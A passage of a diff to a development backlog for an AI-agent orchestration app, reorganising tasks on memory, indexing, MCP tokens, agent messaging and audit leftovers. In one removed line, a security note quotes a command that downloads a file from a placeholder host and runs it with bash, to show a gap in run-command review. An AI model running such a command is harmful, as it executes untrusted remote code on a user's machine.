+With memory gone, nothing a person can reach uses Ollama: the `search` router (`hybridSearch`, already noted unused) and the `indexer` router (only `ollamaStatus` is called, from Settings) have no UI. Doctor still checks Ollama and Settings still offers its URL and model.
+- Decide: wire project search somewhere (notes search, command palette) or remove `search`, `indexer` (except what Settings needs), `indexer/`, the Ollama settings block and the Doctor check
+- If removed: the `search_index`, `file_index` and `file_chunks` tables stay, unused, like `memories`
 
-- Pending: live verify of the injected configs per provider, and the remaining CLIs: aider,
-  goose, amp, kiro, kilocode, crush, factory-droid. Each gets the same shim command + per-agent
-  token env, written at spawn into the agent cwd, removed/revoked on exit (config writers table:
-  T191).
-
----
-
-### T164 — Memory Anchors: memories addressed by the code index `added: 2026-08-12`
-**Priority**: P1-P2 (Wave 3 — pairs with T153 Phase 2; anchor table can land before the full engine) | **Effort**: M | **Source**: idea (Antonio: "las memorias serían alrededor del index") + **`RESEARCH/COCOINDEX_2026_08.md`** (full design in § "Hipótesis")
-
-**Why**
-- Antonio's hypothesis, validated with inverted framing: the index is the COORDINATE SYSTEM
-  memories are addressed in, not where they live. Memories get an address → staleness becomes
-  mechanical (drift ≠ supersede) → recall becomes location-aware (file/symbol/call-graph/
-  co-change before global RRF) — the concrete way MCP memories "get better".
-
-**Scope (from the research doc — see it for the schema)**
-1. `memory_anchor` table (anchor_kind file|symbol|range, symbol_qname, source_hash +
-   snippet_fp, confidence explicit|inferred, state fresh|drifted|orphaned|relocated)
-2. MCP `memory_save` accepts optional anchor (path + symbol/range resolved server-side
-   against extracted declarations — NEVER trust an LLM-freehand qname); infer from
-   turn-touched files when absent
-3. Anchor verifier runs in the SAME sweep as index updates (two-tier mtime/hash check;
-   symbol-level snippet_fp = "someone edited another function → still fresh")
-4. `drifted` = recall penalty + context-pack flag; `orphaned` = suppressed, never deleted
-5. Location-aware recall in context packs: anchored-to-file → referenced symbols →
-   co-change neighbors → global RRF fallback
-
-**Likely files**
-- migration set wave3 (memory_anchor), `memory/store.ts` (+anchor-aware recall),
-  `mcp/exegol-tools.ts` (memory_save anchor param), T153 worker (verifier), Rust core
-  (declaration extractor — see cocoindex `code_ast` as reference impl)
-
----
-
-### T209: Agent messages, ideas from ttt `added: 2026-10-16`
-**Priority**: P3 | **Effort**: S-M | **Source**: review of tasarren/ttt (2026-10-16); the submit retry landed in `feat/msg-submit-confirm`
-
-- **Coalesce a burst to one target**: two or more agents messaging the same one get one notice per boundary ("3 waiting from X, Y; call messages_check") instead of one turn per message. `deliverPendingAgentMessages`, `formatInjection`
-- **`replace_key` and `ttl` on `agent_send`**: a newer status ping supersedes the queued one, stale ones expire. `exegol-protocol.ts`, `exegol-tools.ts`, a `w3_` migration
-- **Read another agent's screen** as an MCP tool (borders and spinners stripped, grep), gated by access mode. Main already holds every ring
-
-### T165 — Messaging stack hardening (simplify follow-ups) `added: 2026-08-12`
-**Priority**: P2 | **Effort**: M | **Source**: 4-agent /simplify over T157–T162 (2026-08-12) — correctness landed in PR #102; these are the larger/architectural residuals
-
-- **Lifecycle event emitter**: `broadcastAgentStatus` (a transport fn) still owns delivery + link firing + `getDb()`, forcing the documented import-cycle workaround. Extract an in-main `agent:turn-ended {agentId, reason}` emitter (notifications/bus pattern) that agent-messaging subscribes to once at bootstrap; spawn-env goes back to broadcast+tray.
-- MCP config writer table + wiring panel from the registry: moved to T191.
-- Per-session token identity: moved to T173.
-- **SessionAlias window-listener → store**: `renamingAgentId` field in the workspace/agents store instead of N window listeners.
-- **mapLinkRow → zod** (agentLinkRowSchema) to match every other table's validated mapping.
-- **AgentDashboard card pass-through CSS** depends on SessionAlias's internal `group/alias`
-  button class: give SessionAlias a prop instead.
-
----
-
-### T185 — Daily-readiness audit `added: 2026-09-22`
-**Priority**: P1 unless noted | **Effort**: S-M each | **Source**: 2026-09-22 code audit + `RESEARCH/EXEGOL_REVIEW_2026_09_05.md` findings #3-#9. Items fixed in the same PR are in `TASK_COMPLETED/2609.md`.
-
-**Dead or missing surface**
-1. Scheduler UI: merged into 11 (one scheduler track).
-2. **Semantic code search (indexer), kept on purpose, not usable yet** (validated 2026-09-29):
+Moved here from T185 on 2026-12-01 (apply only if search is kept):
+- (was T185.2) **Semantic code search (indexer), kept on purpose, not usable yet** (validated 2026-09-29):
    no UI and nothing triggers `indexer.startIndexing`, so `file_index`/`file_chunks` are empty for
    everyone; only the `exegol search` CLI reads them. Before exposing it (UI, an MCP `code_search`
    tool for agents, or both): chunks are 500 lines (likely over the embedding model's context under
    Ollama defaults: truncated vectors, unverified); `semanticSearch` loads every vector of the
    project per query; its header promises FTS/RRF fusion the code does not do; `indexProject`,
    `semanticSearch`, `hybridSearch` have no tests; indexing runs on the main process. Value vs
-   grep must be shown first (agents already grep). The FTS index is separate and alive (memory
-   recall); its `search.*` router has no caller (only memories are indexed)
+   grep must be shown first (agents already grep). Its `search.*` router has no caller since
+   Memory was retired. Wire or remove: decided in T226 (items 12 and 13 apply only if kept)
+- (was T185.12) **Embeddings: a failed call leaves a permanent hole, and a model change never invalidates**
+    (#4, #5): `indexProject` stores the file hash before the vector, so a `null` embedding is never
+    retried; the cache compares content hash only, and `cosineSimilarity` truncates to the shorter
+    dimension. Persist model id, dimension and chunker version per index generation. Before T153.
+- (was T185.13) **Indexer ignores `.gitignore`** (#6): `walkDir` (`project-indexer.ts`) only applies its own
+    exclude list. Symlinks are no longer followed (fe7e264). Use git-aware enumeration.
+
+### T216: Follow-ups from Grok, Cursor and GitHub sub repos `added: 2026-11-05`
+
+- [ ] One trait table for TUI CLIs in `packages/shared/src/types/agent.ts`: `SKIP_PARSING`, `INTERACTIVE_CLI_TYPES` and `CANVAS_ONLY_CLI_TYPES` are kept by hand
+- [ ] Grok and Cursor, once tried in a live session: release source, interrupt key, model roles, Cursor history, MCP
+- [ ] `listIssues` (Tasks section) reads only the root remote
+- [ ] Inner repos: a new session from an ended pane whose worktree row is gone starts at the project root; `beforeAgent` reads the root while teardown reads the repo
+
+---
+
+### T185 — Audit leftovers (2026-09-22 and 2026-09-28) `added: 2026-09-22`
+> Merged T193 (v0.5.0 pre-build audit leftovers, `added: 2026-09-22`) and the 2026-09-28 audit
+> leftovers on 2026-12-01. Items 2, 12 and 13 (indexer) moved to T226.
+**Priority**: P1 unless noted | **Effort**: S-M each | **Source**: 2026-09-22 code audit + `RESEARCH/EXEGOL_REVIEW_2026_09_05.md` findings #3-#9. Items fixed in the same PR are in `TASK_COMPLETED/2609.md`.
+
+**Dead or missing surface**
+1. Scheduler UI: merged into 11 (one scheduler track).
 3. **Parallel runs**: `parallel-run:changed` broadcast is in neither the capabilities IPC list nor
    preload (UI polls every 10s); `agents.cancelParallelRun` has no UI. If every spawn fails the
    run stays `running` forever (was T193.17, merged 2026-10-04).
@@ -615,20 +764,6 @@ exchange-bus MVP only, no headless council executions. Absorbs:
     - Polls keep running while the window is unfocused and hidden tabs stay mounted (panes of a
       hidden kept project already stop: `shown` from `ProjectScope`, 2026-10-21): wire
       TanStack `focusManager` to window blur/focus and `enabled: isVisible` on pane queries
-    - `FloatingBrowser` polls `agents.list` every 5s (shared key makes it win over 30s)
-
-**From the 2026-09-05 review (reproduced there, confirmed still in code 2026-09-22)**
-12. **Embeddings: a failed call leaves a permanent hole, and a model change never invalidates**
-    (#4, #5): `indexProject` stores the file hash before the vector, so a `null` embedding is never
-    retried; the cache compares content hash only, and `cosineSimilarity` truncates to the shorter
-    dimension. Persist model id, dimension and chunker version per index generation. Before T153.
-13. **Indexer ignores `.gitignore`** (#6): `walkDir` (`project-indexer.ts`) only applies its own
-    exclude list. Symlinks are no longer followed (fe7e264). Use git-aware enumeration.
-14. Sidecar memory pressure (rest): shipped with T202 (active rings shrink to 2 MB).
-15. **Memory salience reinforces a negation** (#7, P1 for T158/T164): `classifyObservation`
-    (`salience.ts:51,61`) reinforces "Always run migrations…" with "Never run migrations…" (word
-    similarity > 0.8). Auto-dedup only exact normalized matches; supersession needs an explicit
-    relation, provenance and reason.
 
 **Left from the PR simplify pass** (P2)
 16. **Settings defined three times**: the `Settings` type, `settingsSchema` defaults and
@@ -647,58 +782,43 @@ exchange-bus MVP only, no headless council executions. Absorbs:
     - Search: give the Rust walker a nested-`.git` scope so a workspace is one walk instead of
       the per-folder loop (the loop now runs async on the libuv pool, 2 folders at a time)
 
+**From T193, the v0.5.0 pre-build audit**
+**Distribution**
+3. arm64 only: merged into T195.2.
+4. node-pty `prebuilds/darwin-arm64/spawn-helper` has no exec bit; works only because
+   `rebuild:native` builds `build/Release/spawn-helper`. chmod in an afterPack hook.
+5. Dev and packaged share `~/.exegol` sidecar socket and pid (same SIDECAR_VERSION reuses each
+   other's sidecar). P2.
+6. `@exegol/core-rust` undeclared in `apps/desktop` (knip flags it; it ships by relative path via
+   extraResources). P2.
+
+**Agents**
+10. `getAppSettings` falls back to defaults on bad JSON; the next update saves over the row.
+
+**Pipelines and git**
+12. `{{diff}}` in argv: merged into T183.11.
+13. Without core-rust (`dev:ui`) runs silently use the project root.
+14. Resume/Export pipeline mutations and Git stage/unstage have no onError; renamed or quoted
+    paths break staging.
+15. Pipeline snapshot restore runs on `project.path`; Rust refuses the cross-worktree restore (safe,
+    now visible as a toast). Pass the run's worktree path.
+
+**History, parallel, QA, files**
+16. History adapters: merged into T191; the "resume from history" button is T181's "Resume from
+    history".
+17. Parallel runs Cancel / stuck `running`: merged into T185.3.
+22. P2 debt: `trpcMutate<any>("agents.spawn")` x9; ~30 stale biome suppressions; unused renderer
+    hooks (`use-trpc-mcp`, `-search`, `-budgets`, `-scoring`); MCP serverInfo version hardcoded 1.0.0;
+    CLI package 0.4.0.
+
+**Left from the 2026-09-28 audit** (not release blockers; moved here 2026-12-01)
+- Files: unsaved edits are lost on rename of the open file (keep drafts in a store)
+- Watching: a card waiting for input cannot be collapsed. QA: saving a test does not refresh the
+  list. Tasks: auto-detect never retries once the project loads; GitHub issue
+  cards drag to nothing
+- Nits: prompts empty-state wording; tray "Show/Hide" label stale; Parallel Runs promote has no error
+
 ---
-
-### T200 — Learnings from the October competitor review `added: 2026-10-04`
-**Priority**: P1 for items 1-13 | **Effort**: varies | **Source**: 48 repos (spark tag `exegol`),
-two waves. Evidence, P2 and P3 items: `docs/RESEARCH/COMPETITIVE_UPDATE_2026_10.md`.
-
-Quick ones first (S):
-1. ~~Pre-trust the folder~~ shipped 2026-10-04 (a worktree / pipeline folder inherits the trust
-   the user gave its project, `agents/claude-trust.ts`). Left, the per-repo half:
-   > Merged from T182.3 (`added: 2026-08-19`) on 2026-10-04: **repo-authored run commands have no
-   > review step.** `inspectCommand` on `.exegol/actions.yaml` is a seatbelt, not a boundary: a
-   > `Makefile` target or a `package.json` script reaches the PTY without it, and even in
-   > actions.yaml `curl -o /tmp/x https://e.vil && bash /tmp/x` passes. The honest fix is one
-   > "this repo defines N run commands, review them" confirmation covering every source,
-   > remembered per repo (one per-repo trust step together with the folder pre-trust).
-11. Bundled orchestration skills on our MCP tools (paseo).
-13. Send diff comments to the agent (emdash).
-
-Then (S-M / M):
-4. ~~Follow-up queue + steer~~ shipped 2026-10-04 (`feat/queue-steer`, `TASK_COMPLETED/2610.md`).
-5. ~~Per-turn snapshot, "changes this turn", Undo turn (extends T129)~~: shipped on
-   `feat/undo-turn` (`TASK_COMPLETED/2610.md`), Claude Code hook turns only. Left: the per-file
-   history below, and turn snapshots for CLIs once they have hooks (item 9).
-   > Merged from T179.2 (`added: 2026-08-13`) on 2026-10-04: **per-file local history** as a view
-   > over the same snapshots. Athas keeps per-file snapshots with `reason: save | auto-save |
-   > restore | manual`, content hash, size, and restore-with-diff (`local-history-api.ts`). More
-   > valuable for us because AGENTS edit the files: the oplog stores git trees per operation, so
-   > there is no way to open one file and see its timeline after an agent touched it.
-6. ~~Answer agent questions~~ shipped 2026-10-04 for numbered prompts read from the screen
-   (`feat/answer-prompts`); left: notification buttons, the hook body as a cross-check. Was:
-   Answer agent questions from the Dashboard / notification (PermissionRequest hook body,
-   `ask_user` MCP tool). T133 (remote channel) depends on this.
-   > Merged from T171 (`added: 2026-08-13`) on 2026-10-04: **signed authorization over the agent
-   > bus.** When a step genuinely needs the user, the bus has no way to carry an authorization the
-   > receiver can verify (draco refused Juanito's word and stayed blocked until Antonio went to its
-   > terminal by hand). An agent escalates through the channel; the user approves once from
-   > Exegol (NotificationBus + Attention Inbox); the receiver gets an authorization **signed by
-   > Exegol**, never relayed by the requesting agent. Pairs with T169's ownership question. A
-   > human → agent send from the Dashboard thread needs a sender Exegol verifies (the removed
-   > `messages.send` accepted any sender and never delivered).
-7. React to PR checks, reviews and conflicts: merged into T142 on 2026-10-04.
-8. Plan usage meter (5h / weekly, reset). Priority Order #1: status bar with agents per CLI,
-   Claude plan usage + reset, Codex rate limits.
-9. Hooks for Codex and other CLIs, session id from the hook: extends T191. Already there: codex
-   `hooks.json` is merged globally by `agents/wrappers.ts`; Claude's session id from the hook
-   shipped in #124.
-10. Stuck-agent watchdog ladder.
-    > Merged from T184.15 (`added: 2026-08-22`) on 2026-10-04: **a CLI's own journal is a
-    > liveness signal, not just history.** clay writes a turn as `"pending"` BEFORE the request and
-    > rewrites it after, so a trailing `pending` means "running right now": scrape-free,
-    > ANSI-immune. Extends T181's store readers from "what happened" to "what is happening".
-12. Agent-driven UI over MCP (`pane_open`, `notify`).
 
 ### T195 — Distribution: universal build `added: 2026-04-15`
 > Merged from T45 (CI/CD release pipeline, `added: 2026-04-15`) and T193.3 on 2026-10-04. T195
@@ -714,41 +834,6 @@ Notarization (since 0.5.4) and GitHub releases are done. The build is still arm6
    auto-update goes from one release to the next.
 6. (was T45) Validation CI shipped (`.github/workflows/ci.yml`, PR #115). Remaining: tag-triggered
    package + release workflow, signing secrets (see `GUIDES/RELEASE.md`).
-
-### T193 — v0.5.0 pre-build audit leftovers `added: 2026-09-22`
-**Priority**: P1 unless noted | **Source**: 2026-09-22 pre-build audit. Fixed items are in `TASK_COMPLETED/2609.md`.
-
-**Distribution**
-3. arm64 only: merged into T195.2.
-4. node-pty `prebuilds/darwin-arm64/spawn-helper` has no exec bit; works only because
-   `rebuild:native` builds `build/Release/spawn-helper`. chmod in an afterPack hook.
-5. Dev and packaged share `~/.exegol` sidecar socket and pid (same SIDECAR_VERSION reuses each
-   other's sidecar). P2.
-6. `@exegol/core-rust` undeclared in `apps/desktop` (knip flags it; it ships by relative path via
-   extraResources). P2.
-
-**Agents**
-8. Memory extraction on exit is dead (`extractAndStoreMemories` only via `memory.extract`, never
-   called since 8b26000). Decide: wire on exit or drop from CLAUDE.md.
-10. `getAppSettings` falls back to defaults on bad JSON; the next update saves over the row.
-
-**Pipelines and git**
-12. `{{diff}}` in argv: merged into T183.11.
-13. Without core-rust (`dev:ui`) runs silently use the project root.
-14. Resume/Export pipeline mutations and Git stage/unstage have no onError; renamed or quoted
-    paths break staging.
-15. Pipeline snapshot restore runs on `project.path`; Rust refuses the cross-worktree restore (safe,
-    now visible as a toast). Pass the run's worktree path.
-
-**History, parallel, QA, files**
-16. History adapters: merged into T191; the "resume from history" button is T181's "Resume from
-    history".
-17. Parallel runs Cancel / stuck `running`: merged into T185.3.
-21. Knowledge, Tasks and Add Memory swallow errors; archiving can overwrite `tasks_completed.md`
-    (`task-file-actions.ts:40`).
-22. P2 debt: `trpcMutate<any>("agents.spawn")` x9; ~30 stale biome suppressions; unused renderer
-    hooks (`use-trpc-mcp`, `-search`, `-budgets`, `-scoring`); MCP serverInfo version hardcoded 1.0.0;
-    CLI package 0.4.0.
 
 ---
 
@@ -783,6 +868,10 @@ definition in `agents/registry.ts` so custom providers get it too. Absorbs:
   detection is wanted
 - T174: composer-ready marker + anchor per TUI
 - T172: expected behaviour (asks for authorization before sharing, etc.)
+- (was T163, merged 2026-12-01) MCP config injection: core shipped 2026-08-12 (PR #96, #97;
+  devin and agy later). Left: live verify of the injected configs per provider, and the CLIs
+  without one: aider, goose, amp, kiro, kilocode, crush, factory-droid (same shim command and
+  per-agent token env, written at spawn into the agent cwd, revoked on exit)
 
 ---
 
@@ -801,7 +890,280 @@ definition in `agents/registry.ts` so custom providers get it too. Absorbs:
 
 ---
 
-### T184 — Learnings from fx, eve, pullfrog, openchamber and clay `added: 2026-08-22`
+### T181 — Session history per repo `added: 2026-08-18`
+**Priority**: P2 | **Effort**: S remaining | **Source**: Antonio, 2026-08-18
+
+Core shipped 2026-08-18 (see `TASK_COMPLETED/2608.md`): retention, the merged timeline, and
+local-store adapters for claude-code / codex / opencode. Remaining:
+
+- **Resume from history.** The rows carry the provider's own session id; the launch modal
+  already knows how to resume. A local session Exegol never launched is the interesting case.
+- **Retention** (one sub-section: purge UI, policy file, shell rows). Merged 2026-10-04.
+  - **Purge UI.** Nothing is deleted automatically any more, and `oplog` stores git trees, so the
+    DB grows. There is no user-facing way to reclaim it: Settings needs a size readout and an
+    explicit "purge older than N".
+  - **One retention policy**: retention has three homes and no statement of policy: the shell
+    delete and the ANSI-memory delete in `cleanupStaleData`, plus `agent_events` at 30 days in
+    `notify-handler.ts`. One `db/retention.ts` declaring per-table policy, invoked once.
+  - **`shell` rows are still deleted at startup**, so a terminal tab never appears in history.
+    Correct today (no task, no score); revisit if plain terminals become worth remembering.
+    Deeper, from the round-9 simplify: the *trigger* is wrong. Every other part of the shell
+    lifecycle is handled at EXIT (`agent-session-callbacks.ts` skips scoring/memory/final_output;
+    the renderer store auto-cleans on final status). Delete the row where the shell ends and the
+    startup sweep disappears; it also currently runs before `runStartupRecovery`, whose
+    reattach has explicit handling for shells still alive in the sidecar.
+- `cli_type === "shell"` literal in ~19 places (`isEphemeral` capability): moved to T191.
+- **Derive `capabilities.json` instead of hand-maintaining it.** The parity test stops a
+  procedure shipping dead, but it also makes the trpc half of the allowlist a copy of the
+  router — it can no longer deny anything. The property worth keeping is deny-by-default for
+  a compromised renderer (browser panes are webviews in this app), so the fix is to mark
+  intent AT the router (a `rendererProcedure` builder or `.meta({ exposed: true })`) and
+  generate the file from that, asserting only "exposed ⇔ listed". Then a new procedure is
+  denied until someone opts it in.
+- Normalize paths inside `db/queries/path-claims.ts`: moved to T175.4 (in T165).
+- Per-provider filesystem knowledge (`configDir`, `localHistory`): moved to T191.
+- (was T182.8, merged 2026-12-01) **`listSessionHistory` pagination has no pager yet**: the
+  `, a.id DESC` tiebreaker shipped, but `history.list` still takes no `offset` and the UI has no
+  paging. Add both together.
+
+---
+
+### T166 — MCP shim architecture (deferred from the 2026-08-12 shim review) `added: 2026-08-12`
+**Priority**: P2 | **Effort**: M-L | **Source**: 4-agent shim /simplify — security + correctness landed same day; these are the architectural residuals
+
+(Input caps and the credential warning shipped 2026-08-16; see `TASK_COMPLETED/2608.md`.
+The `.gitignore` upsert bullet was DROPPED: [[T173]] settled that Exegol must not gitignore
+files a team may legitimately version — the warning goes to the human instead. The sidecar's
+own NDJSON reader, `session.clear` and the linear `createNdjsonBuffer` shipped 2026-10-01; see
+`TASK_COMPLETED/2610.md`.)
+
+- **`hello` handshake on connect**: the bridge now sends `hello` with its token and ppid on every
+  connect (MCP connection state per agent). Left: shim version and token source in it, so today the
+  server logs `shim #7` and cannot tell a returning shim from a stranger, nor a stale one
+  from a current one. With it: "3 agents on an outdated shim — restart those sessions"
+  becomes a surfaced, actionable state instead of an invisible failure. Also lets the shim
+  `report` its own state (outbox depth, outage duration, token source) into the activity
+  ring — today the shim is observability-dark (stderr is swallowed by the CLI).
+- **Shim as a thin pipe**: forward raw MCP messages (`mcp_message {token, msg}`) so
+  initialize/ping/tools-list/tools-call/result-encoding all run in the RUNNING app. What
+  stays frozen in a shim then is irreducible: framing, token resolve, reconnect (~60 LOC
+  vs ~270). Every future drift stops needing a per-method proxy.
+- Descriptor table for the per-provider config writers: moved to T191.
+- **Drop `EXEGOL_ACCESS_MODE`**: display-only, stale by construction (never rewritten when
+  the user changes mode), never delivered to codex; enforcement is 100% server-side.
+- codex cwd→token 1:1: moved to T173.
+- **Socket squat probe**: `connect()` succeeding is treated as "another Exegol owns it" —
+  verify `lstat` isSocket + uid, and handshake before trusting; surface "refused to start"
+  in the MCP panel instead of one log line.
+- Extract `provisionAgentMcp`/`deprovision` out of `buildPtyInvocation` (a command builder
+  that writes files, mutates the token registry and starts a socket server).
+
+---
+
+### T173 — Per-session MCP identity, no token in a repo file `added: 2026-08-13`
+**Priority**: P1 (security hygiene) | **Effort**: M | **Source**: Juanito, 2026-08-13 · merges T166 codex cwd→token, T170.2, T182.1
+
+Shipped: no token in a repo file (2026-10-15, configs carry `EXEGOL_MCP_TOKEN_PATH`); codex gets
+its token per session with `-c`; opencode starts `--standalone` and Gemini reads the env alias
+`EXEGOL_MCP_SESSION` (2026-12-01, `TASK_COMPLETED/2612.md`). Measured 2026-12-01 with a probe MCP
+server and two sessions each: opencode 2.4 through its background service gave the second session
+the first one's env and `OPENCODE_CONFIG_CONTENT`; `--standalone` gave each its own. Gemini 0.71
+drops env names matching TOKEN, KEY, AUTH, SECRET and the like (`sanitizeEnvironment`); read in its
+bundle, not run live (the probe folder was not trusted).
+
+Left (2026-12-15, #699: each session now logs `[ExegolMcp] <id> (<cli>) calls with its own token` or another session's, read that after using two sessions of one CLI in one folder):
+1. Devin and Antigravity: not measured (Devin showed nothing in the probe; agy is not run from
+   here). Same probe: two sessions in one folder, each with its own token in the env.
+2. Gemini live: two sessions in one trusted folder, each reaches Exegol as itself.
+3. Continue in a shell (`agents-resume.ts`) writes `opencode -s <id>` without `--standalone` and a
+   typed CLI has no session token: out of scope for now, decide whether to wire it. Same limit
+   when opencode's version cannot be read or the person set `--server`: it starts on the shared
+   service, logged as `[Spawn] <id> opencode ... without --standalone`.
+4. Then close the forgery hole (was T182.1): `ppid` is client-supplied, so `resolveContext` can
+   take the identity of a sibling whose CLI pid the caller names (access capped at its own
+   token). Once every wired CLI carries its own token, require `resolveByParentPid` to land inside
+   the token's own bindings and delete the fallback, the multi-binding registry, the `ps` walk and
+   the `-32003` ambiguity path. A CLI that cannot forward: a unique cwd per session, or refuse the
+   second.
+
+---
+
+### T165 — Agent messaging and coordination follow-ups `added: 2026-08-12`
+> Merged on 2026-12-01: T162 (rooms), T169 (worktree coordination), T170 (durability and
+> idempotency), T172 (orchestration primitives), T175 (round-7 follow-ups), T209 (ideas from
+> ttt), T221 (watch and message without getting in the way), T182.4, T182.6, T183.5, T183.9 and
+> T183.10. Old keys are kept as labels so references still resolve. Shipped since they were
+> filed: `request_id` with payload fingerprint on `agent_send`, `inbox_post` and `inbox_reply`
+> (`w3_050`), the wake-chain cap, held-by reasons, and colabs with inbox threads (T217), which
+> cover part of what rooms were for.
+
+**Priority**: P2 (T172 items P1) | **Effort**: M, split before starting
+
+#### Delivery and receipts
+- (T175.1) **`consumed` means two different things.** Pull-consumed is a receipt (the agent's own
+   authenticated call); turn-consumed is an inference ("a boundary happened after we wrote bytes")
+   that a swallowed submit would report as read. Either add provenance (`via: "pull" | "turn"`) or
+   reserve `consumed` for evidenced reads and call the inferred one `presumed_read`. Absorbs T183.7:
+   mcp_agent_mail asserts it (`ack_required` → `acknowledge_message` → `ack_ts`, plus a "sent N ago,
+   still unacked" view).
+- (T175.2) **`MAX_MESSAGE_CHARS` (12 000) is now incoherent with pointer delivery.** The cap existed because
+   of the paste; bodies now travel as JSON over a socket. The cap is exactly what forces senders to
+   split at send time — the bug pointer delivery was built to kill. Raise it hard, or drop it and
+   bound total queued bytes instead.
+- (T183.10) **A hook is a second delivery route.** We already own the channel (T123 per-agent `--settings`).
+    A `SessionStart`/`PostToolUse` hook printing unread mail costs zero PTY risk and covers exactly
+    what injection cannot: an agent parked on a permission dialog (we correctly refuse to inject),
+    providers with no boundary signal, and post-restart. INVERT both of their defaults — theirs
+    re-prints already-read mail on every Bash call, a permanent token tax.
+- (T221) Delivery proof through the prompt hook, and a deadline
+- (T182.4) **A `queued` message whose receiver's pane was closed reports `delivered: false` on
+   retry** — `agent-messaging.ts#duplicateResult` → `getMessageEntry` returns undefined when
+   either FK is NULL, and `messages` FKs are `ON DELETE SET NULL`. Closing a pane now archives
+   rather than deletes (shipped), so this needs a real delete to trigger — but denormalizing
+   the sender/receiver ids onto the message row would close it for good.
+- (T182.6) **The MCP activity ring loses "connected but never spoke"** — `exegol-server.ts` announces
+   a connection lazily on the first non-`check_path` message, so a shim that connects and dies
+   before its first `list_tools` produces zero records. Announce on the first AUTHENTICATED
+   message instead.
+- (T209) **Coalesce a burst to one target**: two or more agents messaging the same one get one notice per boundary ("3 waiting from X, Y; call messages_check") instead of one turn per message. `deliverPendingAgentMessages`, `formatInjection`
+- (T209) **`replace_key` and `ttl` on `agent_send`**: a newer status ping supersedes the queued one, stale ones expire. `exegol-protocol.ts`, `exegol-tools.ts`, a `w3_` migration
+- (T209) **Read another agent's screen** as an MCP tool (borders and spinners stripped, grep), gated by access mode. Main already holds every ring
+- (T183.9) **`agents_list` spans every project** (`listActiveAgents` filters by status only) and cross-project
+   `agent_send` is unrestricted. Theirs has a per-agent contact policy
+   (`open|auto|contacts_only|block_all`) and a deliberately vague rejection that does not leak
+   whether the recipient exists.
+
+#### Durability and idempotency (T170)
+1. **Generalize idempotency to the RPC layer.** Today only `agent_send` is safely
+   retryable, and the retry is performed by the MODEL following prose. The shim already has
+   a per-call id — make it stable across reconnects and have the server replay the recorded
+   response for a repeated id. Then every tool is retryable and the shim can retry itself.
+   Build it when the SECOND tool needs it, not with another bespoke key. Absorbs T183.8: the
+   same `client_key` with a different body silently returns the old message; store a payload
+   fingerprint and error on mismatch.
+2. Tokenless config: moved to T173.
+3. **Durable delivery outbox.** Absorbs T183.12 and the T174 DDL note: deliveries table with
+   lease token, `attempt_count`, `next_attempt_at`, dead-letter, written in the SAME transaction
+   as the terminal turn event; one outstanding delivery per run enforced in DDL, replay until ack.
+
+#### Claims and worktrees
+- (T175.3) **The worktree preference is honoured by 1 of 4 launchers.** `SpawnAgentModal` reads it;
+   `QuickLaunchBar` and `EmptyPaneContent` omit `useWorktree` entirely (→ shared tree) and
+   `ParallelSpawnModal` hardcodes `true`. If it is a project property it belongs in
+   `projects.default_isolation` (that table already has `default_branch`/`default_ide`) and should
+   be read in `agent-spawn-flow`, not per call site. Matters more now: whether a spawn shares the
+   tree decides whether path claims are load-bearing or dead code.
+- (T175.4) **Claims track: no human surface, no TTL, prefix-only overlap.** Zero tRPC/UI references: the
+   user arbitrates a stuck claim but cannot see or break one, and a stuck `waiting_input` agent holds
+   its files forever (`w3_004_path_claims` has no `expires_at`). Absorbs:
+   - T183.3 TTL: mandatory, clamped [60s, 1y], default 1h, plus renew, force-release, expiry sweep
+   - T183.4 globs: `pathsOverlap` (`path-claims.ts:46`) is `a===b || startsWith`, so
+     `src/**/*.test.ts` never overlaps `src/auth.test.ts`. Conflicts with the T172.1 decision
+     ("NOT globs", module header): decide before building
+   - T181/T182.2 residual: `canonical()` inside `db/queries/path-claims.ts` on insert and every
+     comparison, so no caller can store an unresolved path
+- (T175.5) **`warnIfCommittable` is a log line nobody reads** for a credential in the user's repo. The
+   NotificationBus already carries `resource:warning`/`budget:warning`; this deserves the same.
+   (Made async in round 7 so it no longer blocks the spawn path.)
+- (T183.5) **Commit-time guard.** Our own tool description already admits "writes through shell commands are
+   never intercepted". Their `pre-commit` hook reads active reservations from JSON in the git archive
+   — so it works with the server DOWN — and blocks by default with an explicit bypass env var. We
+   block BEFORE the write, they block after the work is done; the answer is both, not either.
+- (T169) Worktree coordination model (coordinator + workers):
+Two shapes, both real, and messaging should serve each:
+- **One repo, one folder**: the coordinator (e.g. Juanito) holds the main checkout; helpers
+  get their own temporary worktrees so parallel edits don't collide, and hand work back as
+  commits/PRs the coordinator reviews. Needs: spawn-with-worktree from a link/room, and the
+  coordinator being told the branch/PR to review.
+- **Front + back (separate folders)**: no worktree needed — the folders already isolate.
+  The coordinator's value is sequencing and review, not conflict avoidance. This is the
+  cross-project case, so the origin line in the message header matters.
+
+Depends on the T162 link roles (reviewer/feedback) and pairs with T166's per-agent MCP
+identity, which is what makes several agents in one cwd viable at all.
+
+#### Orchestration and rooms
+- (T172.2) **Reports are claims, not evidence.** Both agents reported "lint clean, tsc exit 0" and both
+   were telling the truth — but the coordinator could only know by re-running everything. The
+   bus carries prose only. Note Exegol ALREADY observes the diff (T130 evidence, oplog, scoring):
+   the right altitude is Exegol ATTACHING what it verified (files touched, diff hash, exit codes)
+   to a message, not a self-reported `artifacts` field the agent fills in.
+- (T172.3) **`status` is too coarse.** `running`/`waiting_input` doesn't say whether an agent is on MY
+   task, finished and idle, or off doing something else. Needs task-level state: who assigned
+   what, and where it is.
+- (T162) Phases 1-2 (directed links + roles, `agent_link`) shipped 2026-08-12 (PR #101).
+  Pending from them: dashboard link UI (link icon on cards), `once:false` recurring links
+  live-verify. **Rooms**: N-agent membership, a message to a room fans out (one per boundary
+  per member), the human sees the thread; absorbs T172.4 broadcast and T183.6 threads that
+  survive a restart (`thread_id` column). Weigh against colab threads (T217) and T213's
+  "rooms as group chats" before building
+- (T221) A `watch` role on `agent_link`: the parent hears when a child stops on a question or
+  stalls. To weigh: here or in Orbital
+
+#### Code cleanups (T165)
+- **Lifecycle event emitter**: `broadcastAgentStatus` (a transport fn) still owns delivery + link firing + `getDb()`, forcing the documented import-cycle workaround. Extract an in-main `agent:turn-ended {agentId, reason}` emitter (notifications/bus pattern) that agent-messaging subscribes to once at bootstrap; spawn-env goes back to broadcast+tray.
+- MCP config writer table + wiring panel from the registry: moved to T191.
+- Per-session token identity: moved to T173.
+- **SessionAlias window-listener → store**: `renamingAgentId` field in the workspace/agents store instead of N window listeners.
+- **mapLinkRow → zod** (agentLinkRowSchema) to match every other table's validated mapping.
+- **AgentDashboard card pass-through CSS** depends on SessionAlias's internal `group/alias`
